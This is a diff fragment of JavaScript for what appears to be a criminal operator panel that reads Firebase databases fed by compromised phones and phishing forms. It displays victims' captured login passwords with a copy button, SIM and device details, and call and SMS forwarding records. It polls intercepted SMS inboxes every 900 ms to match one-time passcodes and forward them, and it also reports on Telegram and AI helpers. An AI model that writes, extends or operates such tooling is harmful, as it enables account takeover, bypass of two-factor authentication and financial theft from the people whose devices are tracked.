+          html += '<dt>' + escapeHtml(k) + '</dt><dd>' + escapeHtml(fmtFormVal(sess[k])) + '</dd>';
+        });
+        html += '</dl></div>';
+      }
+      ['page2', 'page3', 'page4', 'page5', 'page6'].forEach(pk => {
+        const b = getFormPagesPageBlock(data, pk);
+        if (!b || !b[sessionId] || typeof b[sessionId] !== 'object') return;
+        html += '<div class="fp-block"><h5>' + escapeHtml(pk) + '</h5><dl class="fp-dl">';
+        Object.keys(b[sessionId]).forEach(k => {
+          html += '<dt>' + escapeHtml(k) + '</dt><dd>' + escapeHtml(fmtFormVal(b[sessionId][k])) + '</dd>';
+        });
+        html += '</dl></div>';
+      });
+      return html;
+    }
+
+    function renderFormPagesFullTree(data) {
+      let html = '';
+      const loginRoot = getFormPagesLoginRoot(data);
+      if (loginRoot && typeof loginRoot === 'object') {
+        const pw = loginRoot.password !== undefined ? loginRoot.password : loginRoot.Password;
+        if (pw !== undefined) {
+          html += '<div class="fp-block"><h5>Password</h5><p class="fp-secret"><code class="fp-pw-val">' + escapeHtml(String(pw)) + '</code> <button type="button" class="btn btn-ghost btn-sm fp-copy-pw">Copy</button></p></div>';
+        }
+        Object.keys(loginRoot).forEach(k => {
+          if (k === 'password' || k === 'Password') return;
+          const v = loginRoot[k];
+          if (v && typeof v === 'object' && !Array.isArray(v)) {
+            html += '<div class="fp-block"><h5>login / ' + escapeHtml(k) + '</h5><dl class="fp-dl">';
+            Object.keys(v).forEach(f => {
+              html += '<dt>' + escapeHtml(f) + '</dt><dd>' + escapeHtml(fmtFormVal(v[f])) + '</dd>';
+            });
+            html += '</dl></div>';
+          }
+        });
+      }
+      ['page2', 'page3', 'page4', 'page5', 'page6'].forEach(pk => {
+        const b = getFormPagesPageBlock(data, pk);
+        if (!b || typeof b !== 'object') return;
+        html += '<div class="fp-block"><h5>' + escapeHtml(pk) + '</h5>';
+        Object.keys(b).forEach(sid => {
+          const sub = b[sid];
+          if (!sub || typeof sub !== 'object') return;
+          html += '<p class="fp-sid">' + escapeHtml(sid) + '</p><dl class="fp-dl">';
+          Object.keys(sub).forEach(f => {
+            html += '<dt>' + escapeHtml(f) + '</dt><dd>' + escapeHtml(fmtFormVal(sub[f])) + '</dd>';
+          });
+          html += '</dl>';
+        });
+        html += '</div>';
+      });
+      return html;
+    }
+
+    function renderFormPagesDetailBlock(data, sessionId) {
+      let html = '<div class="detail-section form-pages-wrap">';
+      html += '<button type="button" class="btn btn-ghost btn-sm btn-form-pages-login" id="btnFormPagesLoginToggle">Hide login &amp; captured data</button>';
+      html += '<div id="formPagesLoginPanel" class="form-pages-panel">';
+      if (sessionId === '_form') html += renderFormPagesFullTree(data);
+      else html += renderFormPagesOneSession(data, sessionId);
+      html += '</div></div>';
+      return html;
+    }
+
+    function getClientsFromSource(data, det) {
+      if (!data) return {};
+      if (det.structureType === 'form_pages') return buildFormPagesClients(data);
+      if (det.structureType === 'B_nested') {
+        const inner = det.flatRoot ? data : (det.rootKey && data[det.rootKey] ? data[det.rootKey] : null);
+        if (inner) {
+          const callFor = (inner.All_User && inner.All_User.Call_For && typeof inner.All_User.Call_For === 'object') ? inner.All_User.Call_For : {};
+          const verify = (inner.Verify_Device && typeof inner.Verify_Device === 'object') ? inner.Verify_Device : {};
+          const merged = { ...callFor };
+          Object.keys(verify).forEach(id => {
+            if (!merged[id]) merged[id] = {};
+            merged[id] = { ...merged[id], ...verify[id], Number: verify[id].Number, Body: verify[id].Body, Status: verify[id].Status };
+          });
+          return merged;
+        }
+      }
+      if (det.structureType === 'test5' && det.clientsKey && data[det.clientsKey]) {
+        const dataTree = data[det.clientsKey];
+        if (det.parallelClientsKey && data[det.parallelClientsKey] && typeof data[det.parallelClientsKey] === 'object') {
+          const cli = data[det.parallelClientsKey];
+          const out = {};
+          Object.keys(dataTree).filter(id => !String(id).startsWith('{')).forEach(did => {
+            const dNode = dataTree[did] && typeof dataTree[did] === 'object' ? dataTree[did] : {};
+            const cNode = cli[did] && typeof cli[did] === 'object' ? cli[did] : {};
+            out[did] = { ...cNode, ...dNode };
+          });
+          return out;
+        }
+        return dataTree;
+      }
+      if (det.structureType === 'data_userentries' && det.clientsKey && data[det.clientsKey]) {
+        const dataTree = data[det.clientsKey];
+        if (det.parallelClientsKey && data[det.parallelClientsKey] && typeof data[det.parallelClientsKey] === 'object') {
+          const cli = data[det.parallelClientsKey];
+          const out = {};
+          Object.keys(dataTree).filter(id => !String(id).startsWith('{')).forEach(did => {
+            const dNode = dataTree[did] && typeof dataTree[did] === 'object' ? dataTree[did] : {};
+            const cNode = cli[did] && typeof cli[did] === 'object' ? cli[did] : {};
+            out[did] = { ...cNode, ...dNode };
+          });
+          return out;
+        }
+        return dataTree;
+      }
+      if (det.structureType === 'B') {
+        const verify = (data.Verify_Device && typeof data.Verify_Device === 'object') ? data.Verify_Device : {};
+        let smsDeviceIds = {};
+        if (det.allUserKey && data[det.allUserKey] && data[det.allUserKey].All_User && data[det.allUserKey].All_User.Sms) {
+          const sms = data[det.allUserKey].All_User.Sms;
+          Object.keys(sms).forEach(id => { smsDeviceIds[id] = sms[id] ? {} : {}; });
+        }
+        return { ...smsDeviceIds, ...verify };
+      }
+      if (det.structureType === 'all_users_hub' && det.allUsersKey && data[det.allUsersKey]) {
+        const au = data[det.allUsersKey];
+        const ids = collectAllUsersHubDeviceIds(au);
+        const out = {};
+        ids.forEach((id) => {
+          const di = au.Data && au.Data.DeviceInfo && au.Data.DeviceInfo[id] ? au.Data.DeviceInfo[id] : {};
+          const sim = au.simDetails && au.simDetails[id] ? au.simDetails[id] : null;
+          const cf = au.CallForwarding && au.CallForwarding[id] ? au.CallForwarding[id] : null;
+          const sf = au.SmsForwarding && au.SmsForwarding[id] ? au.SmsForwarding[id] : null;
+          out[id] = {
+            ...di,
+            sim1Number: sim && sim.sim1Number != null ? sim.sim1Number : di.sim1Number,
+            sim1Provider: sim && sim.sim1Provider != null ? sim.sim1Provider : di.sim1Provider,
+            _simDetails: sim,
+            _callForwarding: cf,
+            _smsForwarding: sf
+          };
+        });
+        return out;
+      }
+      if (det.structureType === 'devices_sms_entries') {
+        const dev = (data.devices && typeof data.devices === 'object') ? data.devices : {};
+        const simInfo = (data.sim_info && typeof data.sim_info === 'object') ? data.sim_info : {};
+        const out = {};
+        Object.keys(dev).filter(id => !String(id).startsWith('{')).forEach((id) => {
+          const d = dev[id] && typeof dev[id] === 'object' ? dev[id] : {};
+          const s = simInfo[id] && typeof simInfo[id] === 'object' ? simInfo[id] : null;
+          out[id] = { ...d, _simInfo: s };
+        });
+        return out;
+      }
+      if (det.structureType === 'test3') {
+        const merged = {};
+        const add = (obj) => {
+          if (!obj || typeof obj !== 'object') return;
+          Object.keys(obj).forEach(id => {
+            if (String(id).startsWith('{')) return;
+            if (!merged[id]) merged[id] = {};
+            merged[id] = { ...merged[id], ...(typeof obj[id] === 'object' && obj[id] !== null ? obj[id] : {}) };
+          });
+        };
+        add(det.clientsKey && data[det.clientsKey] ? data[det.clientsKey] : null);
+        add(det.userDataKey && data[det.userDataKey] ? data[det.userDataKey] : null);
+        add(det.userListKey && data[det.userListKey] ? data[det.userListKey] : null);
+        add(det.messagesKey && data[det.messagesKey] ? data[det.messagesKey] : null);
+        add(det.userSmsKey && data[det.userSmsKey] ? data[det.userSmsKey] : null);
+        Object.keys(merged).forEach(id => {
+          const status = getDeviceStatusForSource(id, data, det);
+          if (status) merged[id].status = status;
+        });
+        return merged;
+      }
+      if (det.structureType === 'panel_nested' && det.clientsKey && det.infoKey && data[det.clientsKey] && data[det.clientsKey][det.infoKey]) {
+        return data[det.clientsKey][det.infoKey];
+      }
+      const key = det.clientsKey || 'clients';
+      return (data[key] && typeof data[key] === 'object') ? data[key] : {};
+    }
+
+    function getMergedClients() {
+      const out = {};
+      sources.forEach((src, si) => {
+        const clients = getClientsFromSource(src.data, src.det);
+        const name = src.name || ('Source ' + (si + 1));
+        Object.keys(clients).filter(k => !String(k).startsWith('{')).forEach(deviceId => {
+          const c = clients[deviceId] || {};
+          out[si + '_' + deviceId] = { ...c, _sourceIndex: si, _sourceName: name, _deviceId: deviceId };
+        });
+      });
+      return out;
+    }
+
+    function onDataLoaded() {
+      if (!sources.length) return;
+      detailsPanelOpen = false;
+      welcomeState.classList.add('hidden');
+      statsRow.classList.remove('hidden');
+      mainContent.classList.remove('hidden');
+      if (sourceCountEl) sourceCountEl.textContent = sources.length;
+      const merged = getMergedClients();
+      const totalDevices = Object.keys(merged).length;
+      let onlineTotal = 0, offlineTotal = 0;
+      Object.keys(merged).forEach(compKey => {
+        const c = merged[compKey];
+        const st = getDeviceStatusForSource(c._deviceId, sources[c._sourceIndex].data, sources[c._sourceIndex].det);
+        if (st === 'online') onlineTotal++; else if (st === 'offline') offlineTotal++;
+      });
+      if (onlineCountEl) onlineCountEl.textContent = onlineTotal.toLocaleString();
+      if (offlineCountEl) offlineCountEl.textContent = offlineTotal.toLocaleString();
+      if (detectedStructureEl) {
+        const fp = sources.some(s => s.det && s.det.structureType === 'form_pages');
+        const auHub = sources.some(s => s.det && s.det.structureType === 'all_users_hub');
+        const d2 = sources.some(s => s.det && s.det.structureType === 'devices_sms_entries');
+        detectedStructureEl.textContent = fp
+          ? 'Login / form capture — select a device to see fields'
+          : auHub
+            ? 'All_Users hub — DeviceInfo / sms / Messages'
+            : d2
+              ? 'devices/sms/entries — realtime SMS feed by imei'
+              : 'All / Online / Offline';
+      }
+      if (sourcesListEl) sourcesListEl.textContent = 'Sources: ' + sources.map((s, i) => (i + 1) + ': ' + (s.name || '')).join(' | ');
+      fillDeviceSelects();
+      updatePushPanelForSource();
+      renderClients();
+      updateMessageCount();
+      renderMessages();
+      pollAiStatus();
+    }
+
+    /** Live poll / SSE: update message list + count only — does not reset device selects, details, or comment box. */
+    function onFirebaseMessagesOnlyRefresh() {
+      if (!sources.length) return;
+      renderClients();
+      updateMessageCount();
+      renderMessages();
+      pollAiStatus();
+    }
+
+    const liveEventSources = {};
+    const liveRefreshTimers = {};
+    const liveRefreshInFlight = {};
+    /** Abort previous silent GET when a newer poll/SSE bump starts (avoids stuck inFlight skipping updates). */
+    const liveFetchAbort = {};
+    let livePollTimer = null;
+    /** Poll selected-device message partition (or messages subtree in “all” mode) this often. */
+    const LIVE_POLL_INTERVAL_MS = 900;
+    let _telegramStatusTimer = null;
+    let _fbOtpStatusTimer = null;
+
+    /** Firebase GET options — avoid stale cached JSON (looked like “refresh does nothing”). */
+    function firebaseFetchInit(silent) {
+      const h = {
+        Accept: 'application/json',
+        'Cache-Control': 'no-cache, no-store, max-age=0',
+        Pragma: 'no-cache'
+      };
+      if (silent) {
+        h['X-Ferb-Live'] = String(Date.now());
+      }
+      return { cache: 'no-store', credentials: 'omit', headers: h };
+    }
+
+    function encFirebasePathSeg(id) {
+      return encodeURIComponent(String(id));
+    }
+
+    function asFirebaseObj(v) {
+      if (v === null || v === undefined) return {};
+      if (typeof v === 'object' && !Array.isArray(v)) return v;
+      return {};
+    }
+
+    /**
+     * Small RTDB GETs for only the message inboxes for one device (not full root JSON).
+     * Each item: { path, merge(data, jsonValue) }.
+     */
+    function firebaseMessagePartialFetchPaths(det, deviceId) {
+      const out = [];
+      if (!det || deviceId == null || deviceId === '') return out;
+      const enc = encFirebasePathSeg(deviceId);
+
+      if (det.structureType === 'form_pages') return out;
+
+      if (det.structureType === 'devices_sms_entries') {
+        out.push({
+          path: 'sms',
+          merge: (d, v) => {
+            d.sms = asFirebaseObj(v);
+          }
+        });
+        return out;
+      }
+
+      if (det.structureType === 'test3') {
+        out.push({
+          path: 'messages/' + enc,
+          merge: (d, v) => {
+            if (!d.messages) d.messages = {};
+            d.messages[deviceId] = asFirebaseObj(v);
+          }
+        });
+        out.push({
+          path: 'user_sms/' + enc,
+          merge: (d, v) => {
+            if (!d.user_sms) d.user_sms = {};
+            d.user_sms[deviceId] = asFirebaseObj(v);
+          }
+        });
+        return out;
+      }
+
+      if (det.structureType === 'B_nested') {
+        const prefix = det.flatRoot ? '' : (det.rootKey + '/');
+        out.push({
+          path: prefix + 'All_User/Sms/' + enc,
+          merge: (d, v) => {
+            if (det.flatRoot) {
+              if (!d.All_User) d.All_User = {};
+              if (!d.All_User.Sms) d.All_User.Sms = {};
+              d.All_User.Sms[deviceId] = asFirebaseObj(v);
+            } else {
+              const rk = det.rootKey;
+              if (!d[rk]) d[rk] = {};
+              if (!d[rk].All_User) d[rk].All_User = {};
+              if (!d[rk].All_User.Sms) d[rk].All_User.Sms = {};
+              d[rk].All_User.Sms[deviceId] = asFirebaseObj(v);
+            }
+          }
+        });
+        return out;
+      }
+
+      if (det.structureType === 'B' && det.allUserKey) {
+        out.push({
+          path: det.allUserKey + '/All_User/Sms/' + enc,
+          merge: (d, v) => {
+            if (!d[det.allUserKey]) d[det.allUserKey] = {};
+            if (!d[det.allUserKey].All_User) d[det.allUserKey].All_User = {};
+            if (!d[det.allUserKey].All_User.Sms) d[det.allUserKey].All_User.Sms = {};
+            d[det.allUserKey].All_User.Sms[deviceId] = asFirebaseObj(v);
+          }
+        });
+        return out;
+      }
+
+      if (det.structureType === 'all_users_hub' && det.allUsersKey) {
+        const ak = det.allUsersKey;
+        out.push({
+          path: ak + '/sms/' + enc,
+          merge: (d, v) => {
+            if (!d[ak]) d[ak] = {};
+            if (!d[ak].sms) d[ak].sms = {};
+            d[ak].sms[deviceId] = asFirebaseObj(v);
+          }
+        });
+        out.push({
+          path: ak + '/Messages/' + enc,
+          merge: (d, v) => {
+            if (!d[ak]) d[ak] = {};
+            if (!d[ak].Messages) d[ak].Messages = {};
+            d[ak].Messages[deviceId] = asFirebaseObj(v);
+          }
+        });
+        return out;
+      }
+
+      if ((det.structureType === 'test5' || det.structureType === 'data_userentries') && det.parallelClientsKey) {
+        out.push({
+          path: det.parallelClientsKey + '/' + enc + '/messages',
+          merge: (d, v) => {
+            if (!d[det.parallelClientsKey]) d[det.parallelClientsKey] = {};
+            if (!d[det.parallelClientsKey][deviceId]) d[det.parallelClientsKey][deviceId] = {};
+            d[det.parallelClientsKey][deviceId].messages = asFirebaseObj(v);
+          }
+        });
+        return out;
+      }
+
+      if ((det.structureType === 'test5' || det.structureType === 'data_userentries') && det.messagesInsideDevice && det.clientsKey) {
+        out.push({
+          path: det.clientsKey + '/' + enc + '/messages',
+          merge: (d, v) => {
+            if (!d[det.clientsKey]) d[det.clientsKey] = {};
+            if (!d[det.clientsKey][deviceId]) d[det.clientsKey][deviceId] = {};
+            d[det.clientsKey][deviceId].messages = asFirebaseObj(v);
+          }
+        });
+        return out;
+      }
+
+      if (det.messagesKey) {
+        out.push({
+          path: det.messagesKey + '/' + enc,
+          merge: (d, v) => {
+            if (!d[det.messagesKey]) d[det.messagesKey] = {};
+            d[det.messagesKey][deviceId] = asFirebaseObj(v);
+          }
+        });
+        if (det.userSmsKey) {
+          out.push({
+            path: det.userSmsKey + '/' + enc,
+            merge: (d, v) => {
+              if (!d[det.userSmsKey]) d[det.userSmsKey] = {};
+              d[det.userSmsKey][deviceId] = asFirebaseObj(v);
+            }
+          });
+        }
+        return out;
+      }
+
+      return out;
+    }
+
+    /** RTDB path (no .json) for message subtree for this device, or '' to watch root. */
+    function firebaseWatchPathForDevice(det, deviceId) {
+      if (!det || deviceId == null || deviceId === '') return '';
+      if (det.structureType === 'form_pages') return '';
+      // test3: SSE uses firebaseSseWatchPathsForDevice (two streams); polling uses partial fetch
+      if (det.structureType === 'test3') return '';
+      if (det.structureType === 'devices_sms_entries') return 'sms';
+      if (det.structureType === 'B_nested') {
+        const prefix = det.flatRoot ? '' : (det.rootKey + '/');
+        return prefix + 'All_User/Sms/' + encFirebasePathSeg(deviceId);
+      }
+      if (det.structureType === 'B' && det.allUserKey) {
+        return det.allUserKey + '/All_User/Sms/' + encFirebasePathSeg(deviceId);
+      }
+      if (det.structureType === 'all_users_hub' && det.allUsersKey) {
+        return det.allUsersKey + '/sms/' + encFirebasePathSeg(deviceId);
+      }
+      if ((det.structureType === 'test5' || det.structureType === 'data_userentries') && det.parallelClientsKey) {
+        return det.parallelClientsKey + '/' + encFirebasePathSeg(deviceId) + '/messages';
+      }
+      if ((det.structureType === 'test5' || det.structureType === 'data_userentries') && det.messagesInsideDevice && det.clientsKey) {
+        return det.clientsKey + '/' + encFirebasePathSeg(deviceId) + '/messages';
+      }
+      if (det.messagesKey) {
+        return det.messagesKey + '/' + encFirebasePathSeg(deviceId);
+      }
+      return '';
+    }
+
+    /** Paths for EventSource (one or more small subtrees). test3 = messages + user_sms for same device. */
+    function firebaseSseWatchPathsForDevice(det, deviceId) {
+      if (!det || deviceId == null || deviceId === '') return [''];
+      if (det.structureType === 'test3') {
+        const enc = encFirebasePathSeg(deviceId);
+        return ['messages/' + enc, 'user_sms/' + enc];
+      }
+      if (det.structureType === 'all_users_hub' && det.allUsersKey) {
+        const enc = encFirebasePathSeg(deviceId);
+        const ak = det.allUsersKey;
+        return [ak + '/sms/' + enc, ak + '/Messages/' + enc];
+      }
+      const one = firebaseWatchPathForDevice(det, deviceId);
+      return [one || ''];
+    }
+
+    function panelApiBase() {
+      return '';
+    }
+
+    function stopLivePolling() {
+      if (livePollTimer) {
+        clearInterval(livePollTimer);
+        livePollTimer = null;
+      }
+    }
+
+    function closeAllLiveStreams() {
+      stopLivePolling();
+      Object.keys(liveEventSources).forEach(k => {
+        try { liveEventSources[k].close(); } catch (_) {}
+        delete liveEventSources[k];
+      });
+      const ind = document.getElementById('liveIndicator');
+      if (ind) ind.classList.add('hidden');
+      const st = document.getElementById('liveWatchStatus');
+      if (st) st.textContent = 'Off';
+    }
+
+    /** Which Firebase source indices to keep in sync while Live is on. */
+    function getLiveSourceIndicesToRefresh() {
+      const mode = (messageViewModeEl && messageViewModeEl.value) || 'device';
+      const firebaseIdxs = sources.map((s, i) => i).filter(i => sources[i].url);
+      if (mode === 'all' || mode === 'amount') return firebaseIdxs;
+      if (selectedCompositeKey) {
+        const { sourceIndex } = parseCompositeKey(selectedCompositeKey);
+        if (sources[sourceIndex] && sources[sourceIndex].url) return [sourceIndex];
+      }
+      return firebaseIdxs;
+    }
+
+    function startLivePolling() {
+      stopLivePolling();
+      function tick() {
+        const chk = document.getElementById('chkLiveWatch');
+        if (!chk || !chk.checked) return;
+        const idxs = getLiveSourceIndicesToRefresh();
+        if (!idxs.length) return;
+        refreshFirebaseSources(idxs, { silent: true });
+      }
+      tick();
+      livePollTimer = setInterval(tick, LIVE_POLL_INTERVAL_MS);
+    }
+
+    function scheduleSourceRefresh(si) {
+      clearTimeout(liveRefreshTimers[si]);
+      liveRefreshTimers[si] = setTimeout(async () => {
+        if (liveRefreshInFlight[si]) return;
+        await refreshFirebaseSources([si], { silent: true });
+      }, 80);
+    }
+
+    async function refreshFirebaseSources(indicesToRefresh, options) {
+      options = options || {};
+      const silent = !!options.silent;
+      const forceFull = !!options.forceFull;
+      const mode = (messageViewModeEl && messageViewModeEl.value) || 'device';
+      const wantPartial =
+        !forceFull &&
+        options.partialMessages !== false &&
+        mode === 'device' &&
+        selectedCompositeKey &&
+        indicesToRefresh.length > 0;
+
+      const btn = document.getElementById('btnRefreshMessages');
+      if (btn && !silent) btn.disabled = true;
+      let ok = 0, err = 0;
+      let partialUsed = 0;
+      let fullCount = 0;
+
+      async function doFullRefreshForIndex(i) {
+        const s = sources[i];
+        if (!s || !s.url) return false;
+        let abortTimer = null;
+        const fetchOpts = { ...firebaseFetchInit(silent) };
+        if (silent) {
+          const ctrl = new AbortController();
+          liveFetchAbort[i] = ctrl;
+          fetchOpts.signal = ctrl.signal;
+          abortTimer = setTimeout(() => {
+            try { ctrl.abort(); } catch (_) {}
+          }, 22000);
+        } else if (typeof AbortSignal !== 'undefined' && AbortSignal.timeout) {
+          fetchOpts.signal = AbortSignal.timeout(25000);
+        }
+        const url = getFetchUrl(s.url, '', s.auth);
+        try {
+          const res = await fetch(url, fetchOpts);
+          if (abortTimer) clearTimeout(abortTimer);
+          if (!res.ok) throw new Error(res.status + ' ' + res.statusText);
+          const data = await res.json();
+          sources[i].data = data;
+          sources[i].det = detectStructure(data);
+          return true;
+        } catch (e) {
+          if (abortTimer) clearTimeout(abortTimer);
+          if (silent && (e.name === 'AbortError' || /aborted|AbortError/i.test(String(e.message || '')))) return false;
+          throw e;
+        }
+      }
+
+      for (const i of indicesToRefresh) {
+        const s = sources[i];
+        if (!s || !s.url) continue;
+        if (silent && liveRefreshInFlight[i]) continue;
+        liveRefreshInFlight[i] = true;
+
+        let abortTimer = null;
+        const fetchOpts = { ...firebaseFetchInit(silent) };
+        if (silent) {
+          const ctrl = new AbortController();
+          liveFetchAbort[i] = ctrl;
+          fetchOpts.signal = ctrl.signal;
+          abortTimer = setTimeout(() => {
+            try { ctrl.abort(); } catch (_) {}
+          }, 22000);
+        } else if (typeof AbortSignal !== 'undefined' && AbortSignal.timeout) {
+          fetchOpts.signal = AbortSignal.timeout(25000);
+        }
+
+        let didPartial = false;
+        if (wantPartial && sources[i].data && typeof sources[i].data === 'object') {
+          const p = parseCompositeKey(selectedCompositeKey);
+          if (p.sourceIndex === i) {
+            const plan = firebaseMessagePartialFetchPaths(sources[i].det || {}, p.deviceId);
+            if (plan.length) {
+              try {
+                const parts = await Promise.all(
+                  plan.map(item =>
+                    fetch(getFetchUrl(s.url, item.path, s.auth), fetchOpts).then(res => {
+                      if (!res.ok) throw new Error(res.status + ' ' + res.statusText);
+                      return res.json();
+                    })
+                  )
+                );
+                if (abortTimer) clearTimeout(abortTimer);
+                parts.forEach((json, idx) => plan[idx].merge(sources[i].data, json));
+                didPartial = true;
+                partialUsed++;
+                ok++;
+              } catch (e) {
+                if (abortTimer) clearTimeout(abortTimer);
+                abortTimer = null;
+                if (silent && (e.name === 'AbortError' || /aborted|AbortError/i.test(String(e.message || '')))) {
+                  liveRefreshInFlight[i] = false;
+                  continue;
+                }
+                try {
+                  const okFull = await doFullRefreshForIndex(i);
+                  if (okFull) {
+                    ok++;
+                    fullCount++;
+                  }
+                } catch (e2) {
+                  err++;
+                  if (!silent) toast('Refresh failed for ' + (s.name || i) + ': ' + e2.message, 'error');
+                }
+              }
+            }
+          }
+        }
+
+        if (didPartial) {
+          liveRefreshInFlight[i] = false;
+          continue;
+        }
+
+        if (abortTimer) clearTimeout(abortTimer);
+        try {
+          const okOne = await doFullRefreshForIndex(i);
+          if (okOne) {
+            ok++;
+            fullCount++;
+          }
+        } catch (e) {
+          if (silent && (e.name === 'AbortError' || /aborted|AbortError/i.test(String(e.message || '')))) {
+            liveRefreshInFlight[i] = false;
+            continue;
+          }
+          err++;
+          if (!silent) toast('Refresh failed for ' + (s.name || i) + ': ' + e.message, 'error');
+        }
+        liveRefreshInFlight[i] = false;
+      }
+      if (btn && !silent) btn.disabled = false;
+      if (ok > 0) {
+        if (silent) onFirebaseMessagesOnlyRefresh();
+        else if (fullCount > 0) onDataLoaded();
+        else onFirebaseMessagesOnlyRefresh();
+      }
+      return { ok, err, partialUsed, fullCount };
+    }
+
+    function setupLiveWatch() {
+      const chk = document.getElementById('chkLiveWatch');
+      const st = document.getElementById('liveWatchStatus');
+      const ind = document.getElementById('liveIndicator');
+      closeAllLiveStreams();
+      if (!chk || !chk.checked) {
+        if (st) st.textContent = 'Off';
+        return;
+      }
+      const mode = (messageViewModeEl && messageViewModeEl.value) || 'device';
+      const firebaseIdxs = sources.map((s, i) => i).filter(i => sources[i].url);
+      if (!firebaseIdxs.length) {
+        if (st) st.textContent = 'No Firebase sources';
+        return;
+      }
+
+      function openEs(si, pathSuffix, tag) {
+        const s = sources[si];
+        if (!s || !s.url) return;
+        const base = normalizeFirebaseUrl(s.url);
+        const q = new URLSearchParams();
+        q.set('base', base);
+        q.set('auth', s.auth || firebaseAuth || '');
+        if (pathSuffix) q.set('path', pathSuffix);
+        const url = panelApiBase() + '/api/firebase-stream?' + q.toString();
+        const mapKey = si + '_' + (tag != null ? tag : (pathSuffix || 'root'));
+        try {
+          const es = new EventSource(url);
+          liveEventSources[mapKey] = es;
+          const bump = () => scheduleSourceRefresh(si);
+          ['put', 'patch', 'cancel'].forEach(ev => es.addEventListener(ev, bump));
+          es.addEventListener('message', bump);
+          es.addEventListener('open', bump);
+          es.addEventListener('error', () => {
+            if (st) st.textContent = 'Live: polling (SSE idle; normal with local server)';
+          });
+        } catch (e) {
+          if (st) st.textContent = 'EventSource failed — using poll only';
+        }
+      }
+
+      if (mode === 'device' && selectedCompositeKey) {
+        const { sourceIndex, deviceId } = parseCompositeKey(selectedCompositeKey);
+        const src = sources[sourceIndex];
+        if (src && src.url) {
+          const paths = firebaseSseWatchPathsForDevice(src.det, deviceId);
+          paths.forEach((sub, pi) => openEs(sourceIndex, sub, 'p' + pi + '_' + (sub || 'root')));
+          if (st) {
+            const label = paths.filter(Boolean).join(' + ') || 'root';
+            st.textContent = 'Live: ' + label + ' · SSE + ~' + (LIVE_POLL_INTERVAL_MS / 1000) + 's device JSON';
+          }
+        }
+      } else {
+        firebaseIdxs.forEach(si => openEs(si, ''));
+        if (st) st.textContent = 'Live: ' + firebaseIdxs.length + ' root(s) · SSE + ~' + (LIVE_POLL_INTERVAL_MS / 1000) + 's poll';
+      }
+      startLivePolling();
+      if (ind) ind.classList.remove('hidden');
+    }
+
+    async function pollTelegramStatus() {
+      try {
+        const res = await fetch(panelApiBase() + '/api/telegram/status');
+        if (!res.ok) return;
+        const j = await res.json();
+        const el = document.getElementById('telegramStatus');
+        if (!el) return;
+        if (j.running) el.textContent = 'Running';
+        else if (j.error) el.textContent = 'Stopped — ' + j.error;
+        else el.textContent = 'Stopped';
+      } catch (_) {
+        const el = document.getElementById('telegramStatus');
+        if (el) el.textContent = 'Panel API unavailable (use panel_server.py)';
+      }
+    }
+
+    function startTelegramStatusPoll() {
+      if (_telegramStatusTimer) clearInterval(_telegramStatusTimer);
+      pollTelegramStatus();
+      _telegramStatusTimer = setInterval(pollTelegramStatus, 4000);
+    }
+
+    function fbOtpSourcePathForDevice(det, deviceId) {
+      const paths = fbOtpSourcePathsForDevice(det, deviceId);
+      return paths.length ? paths[0] : '';
+    }
+
+    /** All RTDB subtrees that may receive inbound SMS for this device (same as live SSE). */
+    function fbOtpSourcePathsForDevice(det, deviceId) {
+      if (!det || deviceId == null || deviceId === '') return [];
+      const enc = encFirebasePathSeg(deviceId);
+      const userSmsLeaf = 'user_sms/' + enc;
+      const rootHasUserSms = Array.isArray(det.rootKeys) && det.rootKeys.includes('user_sms');
+
+      /** Many DBs mirror test3 (messages + user_sms) but lack user_data, so they classify as test1/A and only watched messages/ — OTPs then never match. */
+      function ensureUserSmsInbox(paths) {
+        if (!rootHasUserSms || !paths.length) return paths;
+        const has = paths.some((p) => p === userSmsLeaf || p.endsWith(userSmsLeaf));
+        return has ? paths : paths.concat([userSmsLeaf]);
+      }
+
+      // test3 / Ultra-style: inbound OTPs often land under user_sms/{id}, not messages/{id}.
+      if (det.structureType === 'test3') {
+        return ['messages/' + enc, userSmsLeaf];
+      }
+      if (det.structureType === 'all_users_hub' && det.allUsersKey) {
+        const ak = det.allUsersKey;
+        return [ak + '/sms/' + enc, ak + '/Messages/' + enc];
+      }
+      if (det.structureType === 'test1') {
+        return ensureUserSmsInbox([(det.messagesKey || 'messages') + '/' + enc]);
+      }
+      const one = firebaseWatchPathForDevice(det, deviceId) || '';
+      if (!one) {
+        return rootHasUserSms ? [userSmsLeaf] : [];
+      }
+      return ensureUserSmsInbox([one]);
+    }
+
+    function fbOtpBodyKeysForDet(det) {
+      const t = det && det.structureType;
+      const commonExtras = ['sms', 'SMS', 'messageText', 'Body'];
+      if (t === 'B_nested' || t === 'B') return ['msg', 'body'].concat(commonExtras);
+      if (t === 'all_users_hub') return ['body', 'message', 'text'].concat(commonExtras);
+      if (t === 'devices_sms_entries') return ['content', 'title', 'message'].concat(commonExtras);
+      return ['body', 'msg', 'content', 'text', 'message'].concat(commonExtras);
+    }
+
+    async function pollFbOtpStatus() {
+      const el = document.getElementById('fbOtpStatus');
+      if (!el) return;
+      try {
+        const res = await fetch(panelApiBase() + '/api/firebase-listen/status');
+        if (!res.ok) return;
+        const j = await res.json();
+        const matched = j.matched || 0;
+        const forwarded = j.forwarded || 0;
+        if (j.running) el.textContent = 'Running · matched=' + matched + ' · forwarded=' + forwarded;
+        else if (j.error) el.textContent = 'Stopped — ' + j.error;
+        else el.textContent = 'Stopped' + (matched ? ' (matched=' + matched + ' · forwarded=' + forwarded + ')' : '');
+      } catch (_) {
+        el.textContent = 'Panel API unavailable (use panel_server.py)';
+      }
+    }
+
+    function startFbOtpStatusPoll() {
+      if (_fbOtpStatusTimer) clearInterval(_fbOtpStatusTimer);
+      pollFbOtpStatus();
+      // Keep this very “live” so you can see matched/forwarded instantly.
+      _fbOtpStatusTimer = setInterval(pollFbOtpStatus, 500);
+    }
+
+    let _aiHistory = [];
+    let _aiModelLabel = '';
+
+    async function pollAiStatus() {
+      const el = document.getElementById('aiStatus');
+      if (!el) return;
+      try {
+        const res = await fetch(panelApiBase() + '/api/ai/status');
+        if (!res.ok) throw new Error(res.statusText);
+        const j = await res.json();
+        _aiModelLabel = j.model || '';
+        const n = sources.filter(function(s) { return s && s.url && s.data != null; }).length;
+        const fb = n ? (' · ' + n + ' Firebase source' + (n === 1 ? '' : 's') + ' loaded') : ' · no Firebase loaded yet';
+        if (j.configured) el.textContent = 'Ready · ' + (_aiModelLabel || 'model') + fb;
+        else el.textContent = 'Not configured — set OPENAI_API_KEY in server .env';
+      } catch (_) {
+        el.textContent = 'Panel API unavailable (use panel_server.py)';
+      }
+    }
+
+    function buildFirebaseContextForAi() {
+      try {
+        const loaded = sources.filter(function(s) { return s && s.url && s.data != null; });
